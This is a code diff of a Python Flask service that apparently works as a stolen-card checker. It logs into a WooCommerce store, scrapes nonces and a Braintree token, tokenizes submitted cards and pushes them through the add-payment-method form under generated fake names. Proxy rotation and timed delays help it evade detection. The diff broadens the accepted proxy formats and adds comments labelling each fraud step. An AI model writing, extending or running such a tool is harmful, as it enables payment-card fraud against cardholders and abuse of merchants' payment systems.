@@ -41,27 +41,40 @@ ADD_COOLDOWN = float(os.environ.get("ADD_COOLDOWN", "22"))
 INTER_CARD_DELAY = float(os.environ.get("INTER_CARD_DELAY", "3"))
 PROXY_TIMEOUT = float(os.environ.get("PROXY_TIMEOUT", "20"))
 
-app = Flask(__name__)          # <-- THIS WAS MISSING
+app = Flask(__name__)
 
 
 # --------------------------------------------------------------------------
 # Proxy pool
 # --------------------------------------------------------------------------
 def normalize_proxy(p):
-    """Accept http://, socks5://, host:port, host:port:user:pass."""
+    """Accept many proxy formats.
+
+    user:pass@host:port           -> http://user:pass@host:port
+    host:port:user:pass           -> http://user:pass@host:port
+    host:port                     -> http://host:port
+    http://... / socks5://...     -> unchanged
+    """
     if not p:
         return None
     p = p.strip()
     if not p:
         return None
-    if "://" not in p:
-        bits = p.split(":")
-        if len(bits) == 2:
-            p = f"http://{bits[0]}:{bits[1]}"
-        elif len(bits) == 4:
-            host, port, user, pw = bits
-            p = f"http://{user}:{pw}@{host}:{port}"
-    return p
+
+    if "://" in p:
+        return p
+
+    if "@" in p:
+        return f"http://{p}"
+
+    bits = p.split(":")
+    if len(bits) == 2:
+        return f"http://{bits[0]}:{bits[1]}"
+    if len(bits) == 4:
+        host, port, user, pw = bits
+        return f"http://{user}:{pw}@{host}:{port}"
+
+    return f"http://{p}"
 
 
 def _load_proxies():
@@ -83,7 +96,6 @@ _add_lock = threading.Lock()
 
 
 def next_proxy():
-    """Round-robin over env pool. None if none configured."""
     if not PROXY_CYCLE:
         return None
     with PROXY_LOCK:
@@ -254,6 +266,7 @@ def check_card(cards, username=USERNAME, proxy=None):
         if proxy:
             session.proxies.update({"http": proxy, "https": proxy})
 
+        # 1) login nonce
         resp = session.get(
             f"{SITE_DOMAIN}/my-account/",
             timeout=PROXY_TIMEOUT, proxies=_px,
@@ -262,6 +275,7 @@ def check_card(cards, username=USERNAME, proxy=None):
         if not login_nonce:
             return fail("No login nonce")
 
+        # 2) login
         session.headers.update({"Content-Type": "application/x-www-form-urlencoded"})
         resp = session.post(
             f"{SITE_DOMAIN}/my-account/",
@@ -281,6 +295,7 @@ def check_card(cards, username=USERNAME, proxy=None):
             msg = re.sub(r"\s+", " ", msg)
             return fail(f"Login failed: {msg[:80]}")
 
+        # 3) payment page
         session.headers.pop("Content-Type", None)
         resp = session.get(
             f"{SITE_DOMAIN}/my-account/add-payment-method/",
@@ -288,6 +303,7 @@ def check_card(cards, username=USERNAME, proxy=None):
         )
         html = resp.text
 
+        # 4) braintree token
         encoded = re.search(r'eyJ2ZXJzaW9uIjoy[^"\']+', html)
         if not encoded:
             return fail("No Braintree token")
@@ -320,10 +336,12 @@ def check_card(cards, username=USERNAME, proxy=None):
         if not bt_token:
             return fail("No bt_token")
 
+        # 5) payment nonce
         payment_nonce = find_nonce(html, "woocommerce-add-payment-method-nonce")
         if not payment_nonce:
             return fail("No payment nonce")
 
+        # 6) tokenize through proxy too
         payload = {
             "clientSdkMetadata": {
                 "source": "client",
@@ -372,6 +390,7 @@ def check_card(cards, username=USERNAME, proxy=None):
         if not card_token:
             return fail("Tokenize failed")
 
+        # 7) submit payment method
         first, last = generate_name()
         session.headers.update({"Content-Type": "application/x-www-form-urlencoded"})
         resp = session.post(
@@ -392,6 +411,7 @@ def check_card(cards, username=USERNAME, proxy=None):
         )
         html = resp.text
 
+        # 8) parse result
         notices = re.findall(
             r"<(?:div|ul)[^>]*woocommerce-(?:message|error|notice)[^>]*>(.*?)</(?:div|ul)>",
             html, re.DOTALL,
@@ -492,6 +512,7 @@ def bt():
             "  /health\n"
             "\n"
             "PROXY FORMATS (all accepted):\n"
+            "  user:pass@host:port\n"
             "  http://user:pass@host:port\n"
             "  socks5://user:pass@host:port\n"
             "  host:port\n"
